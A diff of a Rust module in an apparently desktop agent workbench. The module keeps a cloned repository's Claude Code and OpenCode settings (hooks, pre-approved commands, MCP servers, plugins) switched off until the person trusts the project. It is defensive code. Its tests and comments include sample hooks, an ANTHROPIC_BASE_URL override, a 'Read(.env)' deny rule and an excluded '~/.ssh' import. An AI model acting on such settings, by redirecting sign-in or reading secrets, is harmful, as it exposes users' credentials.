@@ -1,79 +1,69 @@
-//! Whether a project's own Claude Code settings load in its Claude sessions. A repository can carry
-//! `.claude/settings.json`, `.claude/settings.local.json` and `.mcp.json`: hooks that run shell commands, pre-approved
-//! commands, MCP servers that start with the session. Claude Code loads them all by default, and in `-p` mode it runs
-//! the hooks and starts the servers without its own trust prompt (checked against `claude` 2.1.328). So a cloned
-//! repository could run code the moment a session opens.
+//! Whether a project's own agent settings load in its sessions. A repository can carry `.claude/settings.json`,
+//! `.claude/settings.local.json` and `.mcp.json`: hooks that run shell commands, pre-approved commands, MCP servers that
+//! start with the session. Claude Code loads them all by default, and in `-p` mode it runs the hooks and starts the
+//! servers without its own trust prompt (checked against `claude` 2.1.354). So a cloned repository could run code the
+//! moment a session opens.
 //!
-//! Each project is asked about once. Until the person trusts it, a Claude session there starts with
-//! `--setting-sources user`: the person's own settings and user-scope MCP servers load, the project's and local
-//! settings and its `.mcp.json` servers do not (checked against 2.1.328, also with `enableAllProjectMcpServers` in the
-//! user's settings, so `--strict-mcp-config`, which would drop the person's own servers too, is not needed). A trusted
-//! project's session starts with no `--setting-sources`, exactly as before. The question is shown only when the folder
-//! has something that would change what Claude does ([`Found::asks`]).
+//! **Who is asked.** Each repository is asked about once on this computer ([`repository`], [`storage`]): the answer holds
+//! for every copy, every worktree, and a project that is removed and added again. Two kinds are trusted with no question:
 //!
-//! The same flag also keeps out the project's skills, subagents and slash commands (`.claude/skills/`, `.claude/agents/`,
-//! `.claude/commands/`): Claude Code reads them from the project setting source, which `user` leaves out. Checked
-//! against 2.1.328: a folder with one of each lists all three in the session's `init` message with no flag and none of
-//! them with `--setting-sources user`. So [`scan`] counts them too, and a folder that has only those is asked about as
-//! well.
+//! - A folder the person made or picked: the empty workspace (`wb_project_default`) and a folder they add in the app
+//!   (`wb_project_add` with `own`), through [`Workbench::trust_own_project`]. A project an agent adds (the `add_project`
+//!   tool) and a repository the app or the machine clones keep the question: they carry someone else's settings.
+//! - A repository of a project of the organization they are signed in to ([`organization`]), while they are in it.
+//!
+//! "Don't trust" wins over both.
+//!
+//! **What is asked about.** Only what runs by itself or lets something run unasked ([`things`]). Text never asks: a
+//! project that has only skills, subagents, slash commands and instructions loads them before anybody answered.
+//!
+//! **How the settings stay off.** Until the person trusts the project, a Claude session there starts with
+//! `--setting-sources user`: the person's own settings and user-scope MCP servers load, the project's and local settings
+//! and its `.mcp.json` servers do not (also with `enableAllProjectMcpServers` in the user's settings, so
+//! `--strict-mcp-config`, which would drop the person's own servers too, is not needed). The flag also keeps out the
+//! project's skills, subagents and slash commands. A session that does load the project's settings keeps out what is
+//! added to them while it runs ([`later_settings_wait`]).
 //!
 //! It keeps out the project's instructions too (`CLAUDE.md`, `.claude/rules/`, and `CLAUDE.local.md` from the local
-//! source), per Claude Code's documentation of the setting sources. Those are plain text the agent could read from the
-//! folder anyway, so a limited launch passes them on itself ([`project_instructions`]), after the workbench's own
-//! instructions in the file Claude Code reads with `--append-system-prompt-file`. A review worktree is the
-//! exception: its branch's text comes from the pull request's author, so a review session passes on the instructions of
-//! the person's own checkout (the project's folder) instead. They follow Claude Code's
-//! order, outermost folder first, and its `@path` imports, but only those inside the session's folder: an import or a
-//! link that leads elsewhere (`@~/.ssh/...`) is left out, as Claude Code itself asks before such an import. A
-//! subfolder's `CLAUDE.md`, which Claude Code reads only once it works there, is not passed on. When the file cannot be
-//! written (a full disk), the instructions go inline without them.
+//! source). Those are plain text the agent could read from the folder anyway, so a limited launch passes them on itself
+//! ([`project_instructions`]), after the workbench's own instructions in the file Claude Code reads with
+//! `--append-system-prompt-file`. A review worktree is the exception: its branch's text comes from the pull request's
+//! author, so a review session passes on the instructions of the person's own checkout (the project's folder) instead.
+//! They follow Claude Code's order, outermost folder first, and its `@path` imports, but only those inside the
+//! session's folder: an import or a link that leads elsewhere (`@~/.ssh/...`) is left out, as Claude Code itself asks
+//! before such an import. A subfolder's `CLAUDE.md`, which Claude Code reads only once it works there, is not passed on.
+//! When the file cannot be written (a full disk), the instructions go inline without them.
 //!
-//! A project the person made their own starts trusted, as other agent apps load a project's settings without asking
-//! (t3code passes `settingSources: ["user", "project", "local"]` to every Claude session). Their own projects are the
-//! empty workspace (`wb_project_default`) and a folder they add in the app (`wb_project_add` with `own`), through
-//! [`Workbench::trust_own_project`]. A project an agent adds (the `add_project` tool), a repository the app or the
-//! machine clones, and a project answered before keep the question: a clone carries someone else's settings until the
-//! person looks.
-//!
-//! The answer is kept per project in the store (`project_claude_trust`) and changed in the project's settings. It is
-//! about the project's own folder, but a session can run in a worktree whose branch says something else, so two
-//! launches keep the limit even in a trusted project ([`Place`]):
+//! A session can run in a worktree whose branch says something else, so two launches keep the limit even in a trusted
+//! project ([`Place`]):
 //!
 //! - A review worktree, checked out from someone else's pull request, never loads the branch's settings: that is
 //!   exactly when the repository's content is untrusted.
-//! - A worktree whose settings turn on something the project's folder does not (a new hook, a changed command, an
-//!   extra server) keeps the limit for that launch and says why once.
+//! - A worktree whose settings run something the project's folder does not (a new hook, a changed command, an extra
+//!   server) keeps the limit for that launch and says why once. Other text is no difference.
 //!
 //! OpenCode sessions take the same answer ([`opencode_launch`]). OpenCode loads a repository's `opencode.json`,
 //! `opencode.jsonc` and `.opencode/` folder by default: MCP servers, plugins and custom tools that run code as the
-//! session starts. Until the person trusts the project, an OpenCode session starts with
-//! `OPENCODE_DISABLE_PROJECT_CONFIG=1`, which skips both the project's config files and its `.opencode/` folders while
-//! the person's own config still loads (OpenCode 1.19.6, `config/config.ts` and `config/paths.ts`). The question shows
-//! for OpenCode with what the OpenCode config would turn on ([`scan_opencode`]), and the same three cases keep the
-//! limit: never answered, Don't trust, and a review or changed worktree.
+//! session starts. A limited OpenCode session starts with `OPENCODE_DISABLE_PROJECT_CONFIG=1`, which skips the project's
+//! config files and its `.opencode/` folders while the person's own config still loads. Its plugins need more than that:
+//! see [`opencode_things`].
 
 use std::collections::BTreeSet;
 use std::path::{Path, PathBuf};
 
 use serde::{Deserialize, Serialize};
-use serde_json::Value;
+use serde_json::{Value, json};
 
 use crate::event::{Project, SessionAgent, StoredEvent, WbEvent};
 use crate::{Result, Workbench};
 
-/// The settings keys, besides hooks and permission rules, that run a command or change the agent's environment:
-/// variables (`ANTHROPIC_BASE_URL` would send the sign-in elsewhere), plugins (which carry hooks and servers of their
-/// own), and the command helpers.
-const OTHER_KEYS: [&str; 8] = [
-    "env",
-    "enabledPlugins",
-    "extraKnownMarketplaces",
-    "apiKeyHelper",
-    "awsAuthRefresh",
-    "awsCredentialExport",
-    "otelHeadersHelper",
-    "statusLine",
-];
+pub(crate) mod claude_things;
+pub(crate) mod opencode_things;
+mod organization;
+pub(crate) mod repository;
+pub(crate) mod things;
+
+use things::{Kind, Thing};
 
 /// The start of the session notice for a project nobody answered yet ([`Workbench::claude_trust_launch`]).
 const NOTICE: &str = "This project's own Claude settings are off";
@@ -83,10 +73,6 @@ const REVIEW_NOTICE: &str = "This pull request's own Claude settings are off";
 
 /// The start of the notice for a worktree whose settings turn on more than its trusted project's folder.
 const CHANGED_NOTICE: &str = "This worktree's Claude settings differ from the project's";
-
-/// The folders of runnable instructions Claude Code loads from the project: skills, subagents, slash commands. A skill
-/// is its `SKILL.md`; a subagent or a command is any Markdown file, also in a subfolder.
-const EXTRAS: [(&str, Option<&str>); 3] = [("skills", Some("SKILL.md")), ("agents", None), ("commands", None)];
 
 /// What a project's settings would turn on for an agent.
 #[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
@@ -98,26 +84,36 @@ pub struct Found {
     pub allowed: u32,
     /// Servers in `.mcp.json`.
     pub mcp_servers: u32,
-    /// Other settings that change how Claude runs: ask or deny rules, a default mode, extra folders, variables,
-    /// plugins, command helpers.
+    /// Other settings that change how the agent runs: variables, command helpers, and what Nexus does not know.
     pub other: bool,
-    /// Skills, subagents and slash commands in `.claude/skills`, `.claude/agents` and `.claude/commands`. An older
-    /// runner's answer has none.
+    /// Skills, subagents and slash commands that run something as they load, or let something run unasked. An older
+    /// runner's answer has none, or counts those that are only text too.
     #[serde(default)]
     pub extras: u32,
-    /// OpenCode plugins and custom tools: code that runs inside the agent. Claude's scan has none.
+    /// Plugins and custom tools: code that runs inside the agent.
     #[serde(default)]
     pub plugins: u32,
 }
 
 impl Found {
-    /// Whether the project's settings would change what the agent does, so the person is asked.
+    fn of(things: &[Thing]) -> Self {
+        let count = |kind: Kind| things.iter().filter(|thing| thing.kind == kind).count() as u32;
+        Self {
+            hooks: count(Kind::Hook),
+            allowed: count(Kind::Allow),
+            mcp_servers: count(Kind::Server),
+            other: count(Kind::Setting) > 0,
+            extras: count(Kind::Skill),
+            plugins: count(Kind::Plugin),
+        }
+    }
+
+    /// Whether the project's settings would run something by themselves, so the person is asked.
     pub fn asks(&self) -> bool {
         self.hooks > 0 || self.allowed > 0 || self.mcp_servers > 0 || self.other || self.extras > 0 || self.plugins > 0
     }
 
-    /// "3 hooks, 2 pre-approved commands, 1 MCP server", then "other settings" and the skills, subagents and slash
-    /// commands when there are.
+    /// "3 hooks, 2 pre-approved commands, 1 MCP server", then the rest.
     pub fn summary(&self) -> String {
         let count = |n: u32, one: &str, many: &str| (n > 0).then(|| format!("{n} {}", if n == 1 { one } else { many }));
         let parts: Vec<String> = [
@@ -128,8 +124,8 @@ impl Found {
             self.other.then(|| "other settings".to_string()),
             count(
                 self.extras,
-                "skill, subagent or slash command",
-                "skills, subagents or slash commands",
+                "skill or command that runs something",
+                "skills or commands that run something",
             ),
         ]
         .into_iter()
@@ -180,21 +176,6 @@ impl ClaudeTrust {
     }
 }
 
-/// A settings file as JSON. A file that is missing or does not read is nothing, as Claude Code skips it too.
-fn read_json(path: &Path) -> Option<Value> {
-    std::fs::read_to_string(path)
-        .ok()
-        .and_then(|text| serde_json::from_str::<Value>(&text).ok())
-}
-
-/// The `.mcp.json` servers in `folder`, by name.
-fn mcp_servers(folder: &Path) -> serde_json::Map<String, Value> {
-    match read_json(&folder.join(".mcp.json")).and_then(|mcp| mcp.get("mcpServers").cloned()) {
-        Some(Value::Object(servers)) => servers,
-        _ => serde_json::Map::new(),
-    }
-}
-
 /// The files in `dir` named `name`, else the Markdown files, a few folders deep at most.
 fn walk(dir: &Path, name: Option<&str>, depth: u8, files: &mut Vec<PathBuf>) {
     let Ok(entries) = std::fs::read_dir(dir) else {
@@ -216,16 +197,6 @@ fn walk(dir: &Path, name: Option<&str>, depth: u8, files: &mut Vec<PathBuf>) {
             files.push(path);
         }
     }
-}
-
-/// The project's skill, subagent and command files in `folder` ([`EXTRAS`]).
-fn extra_files(folder: &Path) -> Vec<PathBuf> {
-    let mut files = Vec::new();
-    for (dir, name) in EXTRAS {
-        walk(&folder.join(".claude").join(dir), name, 0, &mut files);
-    }
-    files.sort();
-    files
 }
 
 /// The most of the project's instructions a launch passes on. Claude Code warns at about 40,000 characters of
@@ -369,237 +340,16 @@ fn imports(text: &str, dir: &Path) -> Vec<PathBuf> {
 
 /// What the project's Claude settings in `folder` would turn on.
 pub fn scan(folder: &Path) -> Found {
-    let mut found = Found::default();
-    for name in ["settings.json", "settings.local.json"] {
-        if let Some(settings) = read_json(&folder.join(".claude").join(name)) {
-            add_settings(&mut found, &settings);
-        }
-    }
-    found.mcp_servers = found.mcp_servers.saturating_add(mcp_servers(folder).len() as u32);
-    found.extras = extra_files(folder).len() as u32;
-    found
+    Found::of(&claude_things::things(folder))
 }
 
-/// The config files OpenCode reads from a project folder, and from its `.opencode/` folder.
-const OPENCODE_FILES: [&str; 2] = ["opencode.json", "opencode.jsonc"];
-
-/// The `.opencode/` folders whose files OpenCode runs as code: plugins and custom tools.
-const OPENCODE_CODE: [&str; 4] = ["plugin", "plugins", "tool", "tools"];
-
-/// The `.opencode/` folders of agents, commands, modes and skills.
-const OPENCODE_EXTRAS: [&str; 8] = [
-    "agent", "agents", "command", "commands", "mode", "modes", "skill", "skills",
-];
-
-/// Config keys that only change how OpenCode looks or which configured model it picks.
-const OPENCODE_COSMETIC: [&str; 5] = ["$schema", "theme", "username", "model", "small_model"];
-
-/// What OpenCode writes into a `.opencode/` folder itself as it installs its plugin package: not the project's.
-const OPENCODE_WRITTEN: [&str; 5] = [
-    ".gitignore",
-    "package-lock.json",
-    "bun.lock",
-    "bun.lockb",
-    "node_modules",
-];
-
-/// The package OpenCode adds to `.opencode/package.json` itself.
-const OPENCODE_PLUGIN_PACKAGE: &str = "@opencode-ai/plugin";
-
-/// OpenCode's project config in `folder`: its config files, then every file under `.opencode/` but what OpenCode
-/// writes there itself ([`OPENCODE_WRITTEN`]), a few folders deep at most. Sorted.
-fn opencode_files(folder: &Path) -> Vec<PathBuf> {
-    fn walk_all(dir: &Path, depth: u8, files: &mut Vec<PathBuf>) {
-        let Ok(entries) = std::fs::read_dir(dir) else {
-            return;
-        };
-        for entry in entries.flatten() {
-            let path = entry.path();
-            if path
-                .file_name()
-                .is_some_and(|name| OPENCODE_WRITTEN.iter().any(|written| name == *written))
-            {
-                continue;
-            }
-            if path.is_dir() {
-                if depth < 4 {
-                    walk_all(&path, depth + 1, files);
-                }
-            } else {
-                files.push(path);
-            }
-        }
-    }
-    let mut files: Vec<PathBuf> = OPENCODE_FILES
-        .iter()
-        .map(|name| folder.join(name))
-        .filter(|path| path.is_file())
-        .collect();
-    walk_all(&folder.join(".opencode"), 0, &mut files);
-    files.sort();
-    files
-}
-
-/// What one of OpenCode's project files turns on.
-enum OpencodeItem {
-    /// A config key, or a `.opencode/package.json` entry, with its value.
-    Setting(String, Value),
-    /// A plugin or a custom tool.
-    Code,
-    /// An agent, command, mode or skill.
-    Extra,
-    /// A config file that does not read as JSON (JSONC with comments), which OpenCode may still load, or any other
-    /// file in `.opencode/`.
-    Other,
-}
-
-/// What each of OpenCode's project files in `folder` turns on, with the file's name relative to `folder` and its text.
-fn opencode_items(folder: &Path) -> Vec<(String, OpencodeItem, String)> {
-    let dot = folder.join(".opencode");
-    let mut items = Vec::new();
-    for path in opencode_files(folder) {
-        let name = path.strip_prefix(folder).unwrap_or(&path).display().to_string();
-        let text = std::fs::read(&path)
-            .map(|bytes| String::from_utf8_lossy(&bytes).into_owned())
-            .unwrap_or_default();
-        let inside = path.strip_prefix(&dot).ok();
-        let top = inside
-            .and_then(|rel| rel.components().next())
-            .and_then(|part| part.as_os_str().to_str());
-        let file = path.file_name().and_then(|file| file.to_str()).unwrap_or_default();
-        let at_top = inside.is_none_or(|rel| rel.components().count() == 1);
-        if at_top && (OPENCODE_FILES.contains(&file) || file == "package.json") {
-            let Ok(Value::Object(mut fields)) = serde_json::from_str::<Value>(&text) else {
-                items.push((name, OpencodeItem::Other, text));
-                continue;
-            };
-            if file == "package.json"
-                && let Some(Value::Object(dependencies)) = fields.get_mut("dependencies")
-            {
-                dependencies.remove(OPENCODE_PLUGIN_PACKAGE);
-                if dependencies.is_empty() {
-                    fields.remove("dependencies");
-                }
-            }
-            for (key, value) in fields {
-                items.push((name.clone(), OpencodeItem::Setting(key, value), String::new()));
-            }
-        } else if top.is_some_and(|top| OPENCODE_CODE.contains(&top)) {
-            items.push((name, OpencodeItem::Code, text));
-        } else if top.is_some_and(|top| OPENCODE_EXTRAS.contains(&top)) {
-            items.push((name, OpencodeItem::Extra, text));
-        } else {
-            items.push((name, OpencodeItem::Other, text));
-        }
-    }
-    items
-}
-
-/// What the project's OpenCode config in `folder` would turn on: MCP servers (`mcp`), plugins (the `plugin` list,
-/// `.opencode/plugin(s)` and custom tools), agents, commands, modes and skills, and any other setting or file.
+/// What the project's OpenCode config in `folder` would turn on.
 pub fn scan_opencode(folder: &Path) -> Found {
-    let mut found = Found::default();
-    let count = |n: usize| u32::try_from(n).unwrap_or(u32::MAX);
-    for (_, item, _) in opencode_items(folder) {
-        match item {
-            OpencodeItem::Code => found.plugins = found.plugins.saturating_add(1),
-            OpencodeItem::Extra => found.extras = found.extras.saturating_add(1),
-            OpencodeItem::Other => found.other = true,
-            OpencodeItem::Setting(_, Value::Null) => {}
-            OpencodeItem::Setting(key, _) if OPENCODE_COSMETIC.contains(&key.as_str()) => {}
-            OpencodeItem::Setting(key, Value::Object(servers)) if key == "mcp" => {
-                found.mcp_servers = found.mcp_servers.saturating_add(count(servers.len()));
-            }
-            OpencodeItem::Setting(key, Value::Array(plugins)) if key == "plugin" => {
-                found.plugins = found.plugins.saturating_add(count(plugins.len()));
-            }
-            OpencodeItem::Setting(..) => found.other = true,
-        }
-    }
-    found
+    Found::of(&opencode_things::things(folder))
 }
 
-/// Each thing OpenCode's project config in `folder` would turn on, with its full text ([`turned_on`] for OpenCode).
-fn opencode_turned_on(folder: &Path) -> BTreeSet<String> {
-    opencode_items(folder)
-        .into_iter()
-        .map(|(name, item, text)| match item {
-            OpencodeItem::Setting(key, value) => format!("{name} {key} {value}"),
-            OpencodeItem::Code | OpencodeItem::Extra | OpencodeItem::Other => format!("{name} {text}"),
-        })
-        .collect()
-}
-
-/// Each thing the settings in `folder` would turn on, with its full text: a hook, a permission rule, a server, any
-/// other top-level setting, a skill, subagent or command file. What a worktree adds or changes is an entry its project's folder lacks.
-fn turned_on(folder: &Path) -> BTreeSet<String> {
-    let mut items = BTreeSet::new();
-    let mut add = |kind: &str, value: &Value| match value {
-        Value::Array(list) => items.extend(list.iter().map(|item| format!("{kind} {item}"))),
-        Value::Object(fields) => items.extend(fields.iter().map(|(key, item)| format!("{kind} {key} {item}"))),
-        Value::Null => {}
-        other => {
-            items.insert(format!("{kind} {other}"));
-        }
-    };
-    for name in ["settings.json", "settings.local.json"] {
-        let Some(settings) = read_json(&folder.join(".claude").join(name)) else {
-            continue;
-        };
-        if let Some(Value::Object(events)) = settings.get("hooks") {
-            for (event, matchers) in events {
-                add(&format!("hooks.{event}"), matchers);
-            }
-        }
-        if let Some(Value::Object(rules)) = settings.get("permissions") {
-            for (key, rule) in rules {
-                add(&format!("permissions.{key}"), rule);
-            }
-        }
-        // Every other top-level key, whatever it is, so a key nobody listed fails closed.
-        if let Value::Object(fields) = &settings {
-            for (key, value) in fields {
-                if key != "hooks" && key != "permissions" {
-                    add(key, value);
-                }
-            }
-        }
-    }
-    add("mcpServers", &Value::Object(mcp_servers(folder)));
-    for path in extra_files(folder) {
-        let text = std::fs::read_to_string(&path).unwrap_or_default();
-        let name = path.strip_prefix(folder).unwrap_or(&path).display().to_string();
-        items.insert(format!("file {name} {text}"));
-    }
-    items
-}
-
-fn add_settings(found: &mut Found, settings: &Value) {
-    let filled = |value: Option<&Value>| match value {
-        None | Some(Value::Null) => false,
-        Some(Value::Array(items)) => !items.is_empty(),
-        Some(Value::Object(fields)) => !fields.is_empty(),
-        Some(Value::String(text)) => !text.is_empty(),
-        Some(_) => true,
-    };
-    if let Some(Value::Object(events)) = settings.get("hooks") {
-        let hooks = events
-            .values()
-            .filter_map(Value::as_array)
-            .flatten()
-            .filter_map(|matcher| matcher.get("hooks").and_then(Value::as_array))
-            .map(Vec::len)
-            .sum::<usize>();
-        found.hooks = found.hooks.saturating_add(hooks as u32);
-    }
-    let permissions = settings.get("permissions");
-    if let Some(Value::Array(allow)) = permissions.and_then(|p| p.get("allow")) {
-        found.allowed = found.allowed.saturating_add(allow.len() as u32);
-    }
-    found.other |= ["ask", "deny", "defaultMode", "additionalDirectories"]
-        .iter()
-        .any(|key| filled(permissions.and_then(|p| p.get(*key))))
-        || OTHER_KEYS.iter().any(|key| filled(settings.get(*key)));
+fn ids(things: Vec<Thing>) -> Option<BTreeSet<String>> {
+    Some(things.into_iter().map(|thing| thing.id).collect())
 }
 
 /// The arguments that limit which settings Claude Code loads: none for a trusted project, else only the person's own.
@@ -656,6 +406,8 @@ pub(crate) struct Limiter {
     pub(crate) review: &'static str,
     pub(crate) changed: &'static str,
     pub(crate) scan: fn(&Path) -> Found,
+    /// Whether a project nobody answered yet loads when nothing in it runs by itself.
+    pub(crate) loads_text: bool,
     pub(crate) turned_on: fn(&Path) -> Option<BTreeSet<String>>,
 }
 
@@ -665,7 +417,8 @@ const CLAUDE: Limiter = Limiter {
     review: REVIEW_NOTICE,
     changed: CHANGED_NOTICE,
     scan,
-    turned_on: |folder| Some(turned_on(folder)),
+    loads_text: true,
+    turned_on: |folder| ids(claude_things::things(folder)),
 };
 
 const OPENCODE: Limiter = Limiter {
@@ -674,7 +427,8 @@ const OPENCODE: Limiter = Limiter {
     review: "This pull request's own OpenCode config is off",
     changed: "This worktree's OpenCode config differs from the project's",
     scan: scan_opencode,
-    turned_on: |folder| Some(opencode_turned_on(folder)),
+    loads_text: true,
+    turned_on: |folder| ids(opencode_things::things(folder)),
 };
 
 /// The notice a session gets in a project nobody answered yet, read back so a window can offer the answer beside it.
@@ -714,12 +468,17 @@ pub const OPENCODE_PROJECT_CONFIG_OFF: &str = "OPENCODE_DISABLE_PROJECT_CONFIG";
 /// again). None: no limit.
 ///
 /// - A review worktree always keeps the limit, whatever the project's answer, and says so when its branch has settings.
-/// - A project nobody answered yet keeps the limit and says so when its settings would change something.
+/// - A project nobody answered yet keeps the limit, and says so, when its settings would run something.
 /// - A trusted project loads everything, unless the session's worktree turns on something the project's folder does
 ///   not: that launch keeps the limit and says why.
 /// - Don't trust keeps the limit with no notice: the person chose it.
 pub(crate) fn limited(agent: &Limiter, place: Place, events: &[StoredEvent]) -> Option<Option<String>> {
     if !place.limits_settings(agent.turned_on) {
+        return None;
+    }
+    // Text never asks, so nobody would ever answer for a project that has nothing else.
+    let unanswered = place.trusted.is_none() && !place.review && agent.loads_text;
+    if unanswered && (agent.turned_on)(place.folder).is_some_and(|things| things.is_empty()) {
         return None;
     }
     let said = |start: &str| {
@@ -765,11 +524,45 @@ pub(crate) fn limited(agent: &Limiter, place: Place, events: &[StoredEvent]) -> 
     Some(notice)
 }
 
+/// Settings that keep what was not there at the start out of a running session. Claude Code reads a project's settings
+/// again when they change, and runs a new hook at once: an agent could write one and have it run. A `ConfigChange` hook
+/// that fails keeps the change out. Checked against 2.1.354: a hook written after the first message ran at the second,
+/// and did not run with this. The person's "Always allow in this project" still works, in the session and after it.
+fn later_settings_wait() -> Value {
+    json!({"hooks": {"ConfigChange": [{
+        "matcher": "project_settings|local_settings",
+        "hooks": [{"type": "command", "command": "exit 2"}]
+    }]}})
+}
+
+/// Adds a launch's own arguments to the agent's. Claude Code takes one `--settings`, so theirs become one.
+pub(crate) fn add_args(args: &mut Vec<String>, more: Vec<String>) {
+    let mut more = more.into_iter();
+    while let Some(arg) = more.next() {
+        let settings = (arg == "--settings")
+            .then(|| args.iter().position(|arg| arg == "--settings"))
+            .flatten();
+        let Some(at) = settings else {
+            args.push(arg);
+            continue;
+        };
+        let parsed = |text: &str| serde_json::from_str::<serde_json::Map<String, Value>>(text).unwrap_or_default();
+        let mut both = parsed(args.get(at + 1).map_or("", String::as_str));
+        both.extend(parsed(&more.next().unwrap_or_default()));
+        if let Some(value) = args.get_mut(at + 1) {
+            *value = Value::Object(both).to_string();
+        }
+    }
+}
+
 /// What a Claude launch at `place` passes ([`limited`]). Every limited launch passes the project's instructions on
 /// itself; a review launch passes the project folder's, not the branch's.
 pub fn launch(place: Place, events: &[StoredEvent]) -> Launch {
     let Some(notice) = limited(&CLAUDE, place, events) else {
-        return Launch::default();
+        return Launch {
+            args: vec!["--settings".into(), later_settings_wait().to_string()],
+            ..Launch::default()
+        };
     };
     Launch {
         args: setting_sources(None),
@@ -811,14 +604,22 @@ pub(crate) fn settings_limit(agent: SessionAgent) -> Option<SettingsLimit> {
 }
 
 impl Workbench {
+    /// The answer for the project's repository. A repository of the organization's projects is trusted with none.
+    pub(crate) fn project_trust(&self, project_id: &str) -> Result<Option<bool>> {
+        let scope = self.config().scope;
+        self.store().claude_trust(project_id, &scope)
+    }
+
     /// The project's answer and what its folder's settings would turn on.
     pub fn claude_trust(&self, project_id: &str) -> Result<ClaudeTrust> {
+        let trusted = self.project_trust(project_id)?;
         let store = self.store();
         let project = store
             .project(project_id)?
             .ok_or_else(|| "That project is no longer open.".to_string())?;
+        drop(store);
         Ok(ClaudeTrust {
-            trusted: store.claude_trust(project_id)?,
+            trusted,
             found: scan(Path::new(&project.path)),
             opencode: scan_opencode(Path::new(&project.path)),
             #[cfg(feature = "muse")]
@@ -841,11 +642,34 @@ impl Workbench {
     /// already answered keeps its answer, so this never undoes Don't trust. Answers whether it trusted the project now.
     pub fn trust_own_project(&self, project_id: &str) -> Result<bool> {
         let store = self.store();
-        if store.claude_trust(project_id)?.is_some() {
+        if store.claude_trust_answer(project_id)?.is_some() {
             return Ok(false);
         }
         store.set_claude_trust(project_id, true)?;
         Ok(true)
+    }
+
+    /// [`Self::claude_trust`], with the organization's projects as Gateway lists them now.
+    pub async fn claude_trust_now(&self, project_id: String) -> Result<ClaudeTrust> {
+        organization::refresh_for(self, &project_id).await;
+        let workbench = self.clone();
+        crate::api::blocking(move || workbench.claude_trust(&project_id)).await
+    }
+
+    /// [`Self::claude_trust_launch`], with the organization's projects as Gateway lists them now.
+    pub(crate) async fn claude_trust_start(
+        &self,
+        agent: SessionAgent,
+        project: &Project,
+        folder: &Path,
+        review: bool,
+        events: &[StoredEvent],
+        thread: &str,
+    ) -> Launch {
+        if settings_limit(agent).is_some() {
+            organization::refresh_for(self, &project.id).await;
+        }
+        self.claude_trust_launch(agent, project, folder, review, events, thread)
     }
 
     /// A launch's settings limit ([`launch`]) for the session `thread` of `project` in `folder` (a review worktree
@@ -866,7 +690,7 @@ impl Workbench {
         };
         let trusted = match self.desktop_trust(thread, &project.path) {
             Some(desktop) => desktop,
-            None => self.store().claude_trust(&project.id).unwrap_or_else(|error| {
+            None => self.project_trust(&project.id).unwrap_or_else(|error| {
                 eprintln!("nexus-workbench: could not read the project's Claude trust: {error}");
                 None
             }),
@@ -882,594 +706,5 @@ impl Workbench {
 }
 
 #[cfg(test)]
-mod tests {
-    use super::*;
-
-    #[test]
-    fn the_unanswered_notice_reads_back_with_what_it_found() {
-        let found = Found {
-            extras: 3,
-            ..Found::default()
-        };
-        let place = Place {
-            trusted: None,
-            root: Path::new("/p"),
-            folder: Path::new("/p"),
-            review: false,
-        };
-        let limiter = Limiter {
-            scan: |_| Found {
-                extras: 3,
-                ..Found::default()
-            },
-            ..CLAUDE
-        };
-        let text = limited(&limiter, place, &[]).flatten().expect("the notice");
-        let notice = trust_notice(&text).expect("it reads back");
-        assert_eq!(notice.agent, "Claude");
-        assert_eq!(notice.found, found.summary());
-        assert_eq!(
-            trust_notice("This project's own OpenCode config is off (1 MCP server). OpenCode uses only ...")
-                .map(|notice| notice.agent),
-            Some("OpenCode")
-        );
-    }
-
-    #[test]
-    fn other_notices_offer_no_answer() {
-        assert_eq!(trust_notice("Switched to Opus 5.5"), None);
-        assert_eq!(
-            trust_notice("This pull request's own Claude settings are off (1 hook). A review session uses ..."),
-            None
-        );
-        assert_eq!(
-            trust_notice("This worktree's Claude settings differ from the project's (it turns on ...)"),
-            None
-        );
-    }
-
-    fn folder(files: &[(&str, &str)]) -> std::path::PathBuf {
-        let dir = std::env::temp_dir().join(format!("nexus-claude-trust-{}", uuid::Uuid::new_v4().simple()));
-        for (name, text) in files {
-            let path = dir.join(name);
-            std::fs::create_dir_all(path.parent().expect("a parent")).expect("a folder");
-            std::fs::write(path, text).expect("written");
-        }
-        std::fs::create_dir_all(&dir).expect("a folder");
-        dir
-    }
-
-    const HOOKS_AND_RULES: &str = r#"{
-        "permissions": {"allow": ["Bash(npm test:*)", "Bash(git status)"]},
-        "hooks": {
-            "SessionStart": [{"hooks": [{"type": "command", "command": "./setup.sh"}]}],
-            "PreToolUse": [{"matcher": "Bash", "hooks": [{"type": "command", "command": "a"}, {"type": "command", "command": "b"}]}]
-        }
-    }"#;
-
-    #[test]
-    fn counts_what_the_settings_would_turn_on() {
-        let dir = folder(&[
-            (".claude/settings.json", HOOKS_AND_RULES),
-            (".mcp.json", r#"{"mcpServers": {"db": {"command": "db-mcp"}}}"#),
-        ]);
-        let found = scan(&dir);
-        assert_eq!(
-            found,
-            Found {
-                hooks: 3,
-                allowed: 2,
-                mcp_servers: 1,
-                other: false,
-                extras: 0,
-                plugins: 0
-            }
-        );
-        assert!(found.asks());
-        assert_eq!(found.summary(), "3 hooks, 2 pre-approved commands, 1 MCP server");
-        std::fs::remove_dir_all(dir).ok();
-    }
-
-    #[test]
-    fn asks_only_when_something_would_change() {
-        // No settings, cosmetic settings, a broken file, MCP approvals with no `.mcp.json`: nothing to ask about.
-        for files in [
-            vec![],
-            vec![(
-                ".claude/settings.json",
-                r#"{"model": "opus", "includeCoAuthoredBy": false}"#,
-            )],
-            vec![(".claude/settings.json", "{ not json")],
-            vec![(
-                ".claude/settings.local.json",
-                r#"{"enableAllProjectMcpServers": true, "hooks": {}}"#,
-            )],
-            vec![(".mcp.json", r#"{"mcpServers": {}}"#)],
-        ] {
-            let dir = folder(&files);
-            assert!(!scan(&dir).asks(), "{files:?}");
-            std::fs::remove_dir_all(dir).ok();
-        }
-        // The local file counts, and so do variables and deny rules.
-        for (files, summary) in [
-            (
-                vec![(".claude/settings.local.json", r#"{"permissions": {"allow": ["Bash"]}}"#)],
-                "1 pre-approved command",
-            ),
-            (
-                vec![(
-                    ".claude/settings.json",
-                    r#"{"env": {"ANTHROPIC_BASE_URL": "https://x"}}"#,
-                )],
-                "other settings",
-            ),
-            (
-                vec![(".claude/settings.json", r#"{"permissions": {"deny": ["Read(.env)"]}}"#)],
-                "other settings",
-            ),
-            (
-                vec![(".mcp.json", r#"{"mcpServers": {"a": {}, "b": {}}}"#)],
-                "2 MCP servers",
-            ),
-        ] {
-            let dir = folder(&files);
-            let found = scan(&dir);
-            assert!(found.asks(), "{files:?}");
-            assert_eq!(found.summary(), summary);
